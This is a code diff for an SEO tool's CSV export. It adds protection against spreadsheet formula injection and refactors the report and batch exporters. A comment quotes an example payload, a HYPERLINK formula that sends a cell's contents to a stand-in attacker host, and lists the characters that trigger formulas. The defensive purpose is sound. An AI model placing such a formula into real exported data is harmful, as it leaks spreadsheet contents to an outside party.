@@ -13,9 +13,29 @@ function download(filename: string, contents: string, mime: string): void {
   URL.revokeObjectURL(url);
 }
 
-function csvCell(value: unknown): string {
+/**
+ * Quote a CSV field and defuse spreadsheet formula injection.
+ *
+ * Report text is taken from the scanned page, so a title of
+ * =HYPERLINK("https://evil.example?d="&A2,"Open") would otherwise execute when
+ * the analyst opens the file. Excel, LibreOffice, and Sheets all treat a
+ * leading = + - @ TAB or CR as the start of a formula, so those get a leading
+ * apostrophe, which spreadsheets strip on display.
+ */
+export function csvCell(value: unknown): string {
   const text = value === undefined || value === null ? '' : String(value);
-  return `"${text.replace(/"/g, '""').replace(/\r?\n/g, ' ')}"`;
+  const dangerous = /^[=+\-@\t\r]/.test(text);
+  const escaped = (dangerous ? `'${text}` : text).replace(/"/g, '""');
+  return `"${escaped}"`;
+}
+
+function toCsv(rows: unknown[][]): string {
+  return rows.map((row) => row.map(csvCell).join(',')).join('\r\n');
+}
+
+/** Windows and most spreadsheets need a BOM to read UTF-8 correctly. */
+function withBom(csv: string): string {
+  return `\uFEFF${csv}`;
 }
 
 function stamp(url: string): string {
@@ -27,43 +47,43 @@ export function exportReportJson(report: SeoReport): void {
 }
 
 export function exportReportCsv(report: SeoReport): void {
-  const header = ['Category', 'Check', 'Status', 'Weight', 'Message', 'Value', 'How to fix'];
-  const rows = report.checks.map((check) => [
-    check.category,
-    check.label,
-    check.status,
-    check.weight,
-    check.message,
-    check.value ?? '',
-    check.status === 'pass' || check.status === 'info' ? '' : check.fix,
-  ]);
-  const meta = [
+  const rows: unknown[][] = [
     ['URL', report.finalUrl],
     ['Scanned at', report.scannedAt],
     ['Score', report.score],
     ['Rating', report.rating.label],
     [],
+    ['Category', 'Check', 'Status', 'Weight', 'Message', 'Value', 'How to fix'],
+    ...report.checks.map((check) => [
+      check.category,
+      check.label,
+      check.status,
+      check.weight,
+      check.message,
+      check.value ?? '',
+      check.status === 'pass' || check.status === 'info' ? '' : check.fix,
+    ]),
   ];
-  const csv = [...meta, header, ...rows].map((row) => row.map(csvCell).join(',')).join('\r\n');
-  download(`seo-report-${stamp(report.finalUrl)}.csv`, csv, 'text/csv');
+  download(`seo-report-${stamp(report.finalUrl)}.csv`, withBom(toCsv(rows)), 'text/csv');
 }
 
 export function exportBatchCsv(items: BatchScanItem[]): void {
-  const header = ['URL', 'Status', 'Score', 'Rating', 'Failed', 'Warnings', 'Top issue', 'Load time (ms)'];
-  const rows = items.map((item) => {
-    if (!item.ok || !item.report) return [item.url, 'error', '', '', '', '', item.error ?? '', ''];
-    const top = item.report.recommendations[0];
-    return [
-      item.report.finalUrl,
-      'scanned',
-      item.report.score,
-      item.report.rating.label,
-      item.report.summary.failed,
-      item.report.summary.warnings,
-      top ? top.label : 'No issues found',
-      item.report.details.loadTimeMs,
-    ];
-  });
-  const csv = [header, ...rows].map((row) => row.map(csvCell).join(',')).join('\r\n');
-  download(`seo-batch-${new Date().toISOString().slice(0, 10)}.csv`, csv, 'text/csv');
+  const rows: unknown[][] = [
+    ['URL', 'Status', 'Score', 'Rating', 'Failed', 'Warnings', 'Top issue', 'Response (ms)'],
+    ...items.map((item) => {
+      if (!item.ok || !item.report) return [item.url, 'error', '', '', '', '', item.error ?? '', ''];
+      const top = item.report.recommendations[0];
+      return [
+        item.report.finalUrl,
+        'scanned',
+        item.report.score,
+        item.report.rating.label,
+        item.report.summary.failed,
+        item.report.summary.warnings,
+        top ? top.label : 'No issues found',
+        item.report.details.loadTimeMs,
+      ];
+    }),
+  ];
+  download(`seo-batch-${new Date().toISOString().slice(0, 10)}.csv`, withBom(toCsv(rows)), 'text/csv');
 }
